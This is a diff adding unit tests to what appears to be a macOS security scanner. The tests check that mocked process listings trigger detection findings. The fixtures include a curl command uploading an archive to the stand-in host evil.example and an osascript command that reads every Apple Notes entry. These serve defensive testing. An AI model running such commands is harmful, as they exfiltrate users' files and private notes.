@@ -427,6 +427,50 @@ class TestStagingAndHome(unittest.TestCase):
         self.assertNotIn("hunter2", json.dumps(res))
 
 
+class TestProcesses(unittest.TestCase):
+    def test_deleted_executable_in_risky_location_flagged(self):
+        ps_comm = "99999 1 501 /private/tmp/.deleted_stealer_test_nonexistent\n"
+        ps_args = "99999 /private/tmp/.deleted_stealer_test_nonexistent --silent\n"
+
+        def fake_run(cmd, timeout=15):
+            if "comm=" in " ".join(cmd):
+                return 0, ps_comm, ""
+            return 0, ps_args, ""
+
+        with mock.patch.object(scan, "run_cmd", side_effect=fake_run):
+            res = scan.check_processes()
+        hits = [f for f in res["findings"] if f["code"] == "process_deleted_executable"]
+        self.assertEqual(len(hits), 1)
+        self.assertEqual(hits[0]["severity"], scan.HIGH)
+        self.assertEqual(hits[0]["path"], "/private/tmp/.deleted_stealer_test_nonexistent")
+
+    def test_expanded_proc_arg_rules(self):
+        ps_comm = (
+            "99991 1 501 /usr/bin/curl\n"
+            "99992 1 501 /usr/bin/osascript\n"
+        )
+        ps_args = (
+            "99991 /usr/bin/curl -F file=@/Users/Shared/dump.tar.gz https://evil.example/up\n"
+            "99992 /usr/bin/osascript -e 'tell application \"Notes\" to get body of every note'\n"
+        )
+
+        def fake_run(cmd, timeout=15):
+            if "comm=" in " ".join(cmd):
+                return 0, ps_comm, ""
+            return 0, ps_args, ""
+
+        old = scan.STRICT_PRIVACY
+        try:
+            scan.STRICT_PRIVACY = False
+            with mock.patch.object(scan, "run_cmd", side_effect=fake_run):
+                res = scan.check_processes()
+        finally:
+            scan.STRICT_PRIVACY = old
+        codes = {f["code"] for f in res["findings"]}
+        self.assertIn("curl_upload", codes)
+        self.assertIn("osascript_exfil_or_shell", codes)
+
+
 class TestToolchain(unittest.TestCase):
     def test_path_entries(self):
         with tempfile.TemporaryDirectory() as d:
